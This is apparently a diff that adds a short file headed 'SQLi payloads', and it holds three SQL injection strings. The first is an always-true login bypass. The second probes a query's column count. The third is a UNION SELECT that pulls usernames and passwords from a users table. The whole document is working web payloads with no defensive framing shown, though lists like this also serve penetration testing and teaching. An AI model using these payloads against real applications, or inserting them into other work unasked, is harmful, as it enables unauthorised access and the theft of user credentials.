@@ -1,0 +1,4 @@
+﻿# SQLi payloads
+1' OR '1'='1
+1' ORDER BY 2-- -
+1' UNION SELECT user,password FROM users-- -
